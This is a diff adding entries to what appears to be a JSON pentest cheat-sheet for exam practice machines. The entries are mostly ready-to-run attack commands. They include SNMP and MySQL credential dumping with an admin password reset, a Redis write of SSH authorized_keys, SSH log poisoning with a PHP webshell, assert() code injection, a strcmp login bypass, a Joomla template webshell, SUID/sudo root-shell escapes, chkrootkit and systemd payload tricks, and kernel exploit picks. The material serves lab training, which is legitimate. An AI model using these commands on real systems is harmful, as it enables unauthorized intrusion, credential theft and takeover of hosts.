@@ -1414,6 +1414,10 @@
    {
     "cmd": "nmap -sV -p '<PORT>' --script 'rmi-dumpregistry,irc-unrealircd-backdoor,auth-owners' $IP",
     "explanation": "The banner looks like Java RMI (1099), IRC (6667, 6697) or ident (113): dump the RMI registry, test UnrealIRCd 3.2.8.1 for its backdoor, or ask ident which user owns each open port."
+   },
+   {
+    "cmd": "for p in 7469 8475 9842; do nmap -Pn --max-retries 0 -p $p $IP; done; nmap -Pn -p 22 $IP",
+    "explanation": "SSH shows filtered while the rest of the host answers: suspect port knocking. Read /etc/knockd.conf through a file read (LFI) for the real sequence, put it in place of these three ports, then 22 opens."
    }
   ],
   "conditional": {
@@ -3032,6 +3036,10 @@
    {
     "cmd": "snmpbulkwalk -v2c -c public $IP 1.3.6.1.2.1.25 | grep -iE '/home/|/root/|RESET|SUID|\\.ssh'",
     "explanation": "The HRSWRunName / HRSWInstalledName / HRSWRunParameters subtrees often leak SUID binary paths, usernames and loot filenames by their presence on the running-process list. One grep decides whether this host has a credible local-user privesc path before you ever log in."
+   },
+   {
+    "cmd": "snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.4.2.1.5",
+    "explanation": "Process arguments for every running process. Services started with a password on the command line show it here, and the process names tell you which software to search for an exploit."
    }
   ],
   "conditional": {
@@ -4899,6 +4907,11 @@
     "see": "Usernames but no password, and a login service open",
     "then": "Targeted spraying with the names you have",
     "next": "v6-exp-userspray"
+   },
+   {
+    "see": "199 (smux) open, or a hostname named after a product",
+    "then": "SNMP is probably on UDP 161: walk it for the process list",
+    "next": "v3-sa-7"
    }
   ]
  },
@@ -5080,6 +5093,10 @@
    {
     "cmd": "puttygen key.ppk -O private-openssh -o id_rsa",
     "explanation": "A .ppk from a Windows box is not an OpenSSH key until you convert it"
+   },
+   {
+    "cmd": "ssh '<USER>'@$IP -t 'bash --noprofile'",
+    "explanation": "The login drops you in a restricted shell (rbash: cd and / in commands are refused): ask for a normal bash at login. Inside one already: vi, then :set shell=/bin/bash and :shell, then export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin."
    }
   ],
   "priority": 27,
@@ -6274,6 +6291,10 @@
    {
     "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/mysql-betterdefaultpasslist.txt -I mysql://$IP",
     "explanation": "No login: the default-credential combo list after blank root, root:root, root:toor"
+   },
+   {
+    "cmd": "mysql -h $IP -u '<USER>' -p'<PASS>' --skip-ssl -e \"SELECT user_login,user_pass FROM wordpress.wp_users; UPDATE wordpress.wp_users SET user_pass=MD5('Atlas-Chang3d!26') WHERE user_login='admin';\"",
+    "explanation": "Database access to an application is access to its admin account: dump the user table to crack, and reset the admin password to log in to the app. Change the database and table names to the application's. Record the original hash to restore it."
    }
   ],
   "priority": 21,
@@ -6773,6 +6794,10 @@
    {
     "cmd": "redis-cli -h $IP --scan --pattern '*'",
     "explanation": "Read the keyspace before writing anything - session tokens and cached credentials have carried boxes on their own"
+   },
+   {
+    "cmd": "(echo; echo; cat ~/.ssh/id_rsa.pub; echo; echo) | redis-cli -h $IP -x set atlas && redis-cli -h $IP config set dbfilename authorized_keys && redis-cli -h $IP save",
+    "explanation": "Completes the SSH key write after config set dir pointed at a .ssh folder (/var/lib/redis/.ssh, /home/<user>/.ssh or /root/.ssh): the saved file is your public key, so ssh in as that user."
    }
   ],
   "priority": 24
@@ -7073,6 +7098,15 @@
    {
     "cmd": "curl -s -o /dev/null -w '%{http_code}\\n' <PROTO>://$IP:<PORT>/console",
     "explanation": "WHEN the Server header says Werkzeug or Python: 200 here is the debug console. Unlocked, it runs Python as the web user: import os; os.popen('id').read(). Asking for a PIN, it needs a file read (LFI) to compute, so record it as a lead and keep going."
+   },
+   {
+    "cmd": "curl -s -A 'GoogleBot' <PROTO>://$IP:<PORT>/robots.txt",
+    "explanation": "WHEN robots.txt answers with a refusal aimed at your browser or tool: ask as a search engine crawler."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Several web ports show the same page: fuzz every one separately, they can serve different files. An upload on one port may be served from another - read the upload response for the path (seen on Katana, Geisha, Seppuku)."
    }
   ],
   "seeAlso": [
@@ -7551,6 +7585,20 @@
    {
     "cmd": "curl -s http://$IP/phpinfo.php | grep -iE 'DOCUMENT_ROOT|disable_functions|allow_url_include|session.save_path|upload_tmp_dir'",
     "explanation": "A phpinfo page (also try /info.php) answers the questions an LFI needs: the web root to aim a webshell at, whether RFI is possible (allow_url_include On), where session files live for session poisoning, and which functions a shell cannot use."
+   },
+   {
+    "cmd": "ssh '<?php system($_GET[\"c\"]); ?>'@$IP",
+    "explanation": "The include reaches /var/log/auth.log and SSH is open: a login attempt with PHP as the username is written to the log. Answer the password prompt with anything, then include /var/log/auth.log with &c=id."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Anonymous FTP is writable on the same host: upload the PHP shell there and include it by path. The FTP root is anon_root in /etc/vsftpd.conf, usually /var/ftp/pub/ (seen on Inclusiveness)."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "The page refuses ../ with a \"hacking attempt\" message: the check may be a PHP assert(). Send page=' and die(system('id')) or ' - output of id means code execution without any traversal (seen on Assertion101)."
    }
   ],
   "conditional": {
@@ -8359,6 +8407,11 @@
     "cmd": "cewl http://$IP -d 3 -m 5 -w custom-words.txt && hydra -l admin -P custom-words.txt $IP http-post-form '/login:username=^USER^&password=^PASS^:F=Invalid'",
     "explanation": "Build wordlist from target site then brute force — surprisingly effective",
     "note": "cewl builds a wordlist from the site's own text, which works well on themed exam machines. Mind that it needs to crawl first, so give it a moment before the hydra run."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Defaults that worked on practice boxes: admin:admin (web admin panels, CS-Cart, bookstore apps), nagiosadmin:admin (Nagios XI), tomcat:s3cret (Tomcat manager), sa with a blank password (H2 console on 8082), postgres:postgres, root:root or a blank root password (MySQL), vagrant:vagrant (Vagrant-built hosts). A default login often unlocks an authenticated public exploit."
    }
   ],
   "conditional": {
@@ -9208,6 +9261,10 @@
     "cmd": "' UNION SELECT 1,'admin','fakepasshash'-- -",
     "explanation": "UNION-based auth bypass — inject a fake valid row (adjust column count)",
     "note": "Needs the column count and the right column order, so it belongs after you know the query shape from the UNION card. A fake hash only works where the application compares in SQL, not in code."
+   },
+   {
+    "cmd": "curl -s -i -d 'username=admin&password[]=' <PROTO>://$IP:<PORT>/login.php",
+    "explanation": "A source backup shows the login compares with strcmp(): sending the password as an array makes strcmp return NULL, which PHP treats as equal. A redirect or session cookie means you are in (seen on Potato)."
    }
   ],
   "seeAlso": null
@@ -11373,6 +11430,11 @@
     "cmd": "python3 -c \"import requests; s=requests.Session(); s.post('http://$IP/administrator/index.php', data={'username':'admin','passwd':'password','task':'login'})\"",
     "explanation": "A scripted login attempt against the administrator panel",
     "note": "Joomla requires a per-session CSRF token in this form, so this request returns the login page even with correct credentials. Test credentials in a browser and read a login page as untested."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Admin access to Joomla: Extensions, Templates, pick the active template, edit error.php and paste a PHP shell, then request /templates/<template>/error.php. When rockyou fails on the admin login, build the wordlist from the site with cewl."
    }
   ],
   "conditional": {
@@ -13142,6 +13204,16 @@
     "cmd": "sudo tcpdump -i lo -A 2>/dev/null | grep -i pass",
     "explanation": "Only when sudo -l allows tcpdump: sniff the loopback interface for a local service logging in with a cleartext password (PEN-200 18.2.2).",
     "env": "linux"
+   },
+   {
+    "cmd": "find / \\( -name .htpasswd -o -name logins.json -o -name key4.db -o -name '.*_history' -o -name .viminfo \\) 2>/dev/null",
+    "explanation": "Password files tools overlook: .htpasswd hashes, Firefox saved logins (copy logins.json and key4.db to Kali and decrypt them), and every history file (.bash_history, .mysql_history, .viminfo).",
+    "env": "linux"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Try the simple ones before anything clever: su to each user in /home with the username as the password, and su root with root, toor and password. Crack every hash from an application's user table and try each on the local users too."
    }
   ],
   "seeAlso": null
@@ -13556,6 +13628,16 @@
     "cmd": "find . -exec /bin/bash -p \\; -quit",
     "explanation": "find itself is SUID: -p keeps the effective root UID, so this is a root shell. The same idea works for any SUID binary GTFOBins lists with a shell escape.",
     "env": "linux"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "A SUID program that reads files (base32, base64, xxd, cat, mawk): read /root/.ssh/id_rsa or /etc/shadow with it. A SUID program that downloads (wget, curl, aria2c): fetch your public key into /root/.ssh/authorized_keys. A SUID interpreter or editor (php, python, vim, gdb, zsh, hping3, cpulimit): GTFOBins has the shell line."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "A SUID binary that is not part of the distribution (a vendor name such as Serv-U): searchsploit its name for a local exploit. A custom one: run strings on it - a command called without a full path means PATH hijack."
    }
   ],
   "seeAlso": null
@@ -13666,6 +13748,21 @@
     "cmd": "sudo -u#-1 /bin/bash",
     "explanation": "CVE-2019-14287. On sudo before 1.8.28, a rule that permits running as any user EXCEPT root can be turned into root by asking for UID -1",
     "note": "Needs sudo older than 1.8.28 AND a rule of the (ALL, !root) shape. Check the version with sudo -V before spending time here."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "The rule has a wildcard path, such as (root) /bin/nice /notes/*: the * also matches ../ so /notes/../home/<you>/x.sh runs your own script as root (seen on Potato)."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "The rule runs a script that passes your input to exec(), eval() or a shell: type the command you want as the input, for example import os; os.system('/bin/sh')."
+   },
+   {
+    "cmd": "sudo mysql -e '\\! /bin/sh'",
+    "explanation": "sudo allows mysql: the client's shell escape is a root shell. The same idea applies to any allowed program with a shell escape (git -p help, then !/bin/sh).",
+    "env": "linux"
    }
   ],
   "seeAlso": null
@@ -14198,6 +14295,11 @@
     "cmd": "./chisel client ATTACKER_IP:8000 R:8080:127.0.0.1:8080",
     "explanation": "Chisel client on the target, dialling back to your listener and forwarding the internal port to it",
     "note": "Runs on the target, so the binary has to get there first and be the right architecture. ATTACKER_IP must be reachable outbound from the target."
+   },
+   {
+    "cmd": "ps aux | grep -E 'php -S|http.server|flask|node |java ' | grep -v grep",
+    "explanation": "A root-owned development web server bound to localhost: if the folder it serves is writable, replace a page with your payload and request it with curl from the box (seen on Solstice).",
+    "env": "linux"
    }
   ],
   "install": "chisel is not an installed package on this Kali: ~/evil/chisel (Linux, v1.10.1) and ~/evil/chisel.exe (Windows) are staged and match. Client and server versions must match. Ligolo-ng is installed and is the mentors' tool - use it first.",
@@ -14405,6 +14507,11 @@
     "cmd": "watch -n 1 'ls -al /bin/bash'",
     "explanation": "pspy shows a root job that touches /bin/bash or runs your writable script: watch for the SUID bit (-rwsr-xr-x) to appear, then /bin/bash -p is a root shell (mentor session: Snoops).",
     "env": "linux"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "pspy shows chkrootkit running as root: version 0.49 executes /tmp/update. Create that file with your payload and make it executable (EDB 33899)."
    }
   ],
   "install": "pspy is not part of Kali. Run the first command once on Kali to put pspy64 and pspy32 in ~/evil, the folder you serve tools from.",
@@ -14584,6 +14691,11 @@
    {
     "cmd": "find / -writable -name '*.timer' 2>/dev/null",
     "explanation": "Writable timer files, which let you change the schedule - useful when a daily job would otherwise fall outside your exam window"
+   },
+   {
+    "cmd": "find /etc/systemd /lib/systemd /usr/lib/systemd /etc/init.d /usr/bin /usr/local/bin -writable -type f 2>/dev/null",
+    "explanation": "sudo -l allows reboot, shutdown or halt: look for a service unit or boot-time script you can write. Set ExecStart to your payload and User=root in a unit (or append to the script), reboot, and it runs as root (seen on Hetemit, Tre).",
+    "env": "linux"
    }
   ],
   "seeAlso": null
@@ -15002,6 +15114,11 @@
    {
     "cmd": "searchsploit -m 40839 && gcc -pthread 40839.c -o dirty -lcrypt",
     "explanation": "[KALI] DirtyCow, CVE-2016-5195, kernels 2.6.22 to the 4.8.3 fix, /etc/passwd method. Compile on the target where you can; it adds a root user named firefart"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Versions that came up on practice boxes: Ubuntu 12.04 to 15.04 with kernel 3.13 to 3.19 - overlayfs, EDB 37292. Ubuntu 16.04 with kernel 4.4.0 - EDB 45010. Kernel 3.2 to 4.8 on older builds - Dirty COW, EDB 40839. Match the exact release and kernel first, and compile on the target when gcc is there."
    }
   ],
   "install": "PwnKit is not in the local Exploit-DB: download the release binary from https://github.com/ly4k/PwnKit into ~/evil before the exam. DirtyPipe (50808) and DirtyCow (40839) come from searchsploit -m.",
